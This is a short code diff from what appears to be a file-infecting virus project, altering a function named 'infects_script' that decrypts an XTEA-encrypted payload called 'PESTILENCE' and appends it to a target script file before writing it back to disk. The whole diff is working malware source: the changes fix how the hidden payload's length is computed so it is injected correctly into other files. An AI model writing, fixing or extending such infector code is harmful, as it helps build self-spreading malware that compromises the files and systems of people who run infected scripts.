@@ -480,19 +480,18 @@ int infects_32(t_binary *binary, char *full_path)
 int infects_script(t_binary *binary, char *full_path)
 {
     size_t len      = sizeof(PESTILENCE) / sizeof(uint32_t);
+    char *str       = decrypt_xtea(len, PESTILENCE);
+    if(!str)
+        return(1);
     t_pestilence p  = {0};
     p.binary        = binary;
-    p.target_size   = p.binary->file_size + len + 2;
+    p.target_size   = p.binary->file_size + strlen(str) + 2;
     p.target_file   = ft_calloc(1, p.target_size);
-    
     if(!p.target_file)
         return(free_packer(&p, 1));
     ft_memcpy(p.target_file, p.binary->buffer, p.binary->file_size);
     ft_memcpy(p.target_file + p.binary->file_size, "\n#", 2);
-    char *str = decrypt_xtea(len, PESTILENCE);
-    if(!str)
-        return free_packer(&p, 1);
-    ft_memcpy(p.target_file + p.binary->file_size + 2, str, len);
+    ft_memcpy(p.target_file + p.binary->file_size + 2, str, strlen(str));
     memset(str, 0, strlen(str));
     free(str);
     if(!write_output(p.target_file, p.target_size, full_path))
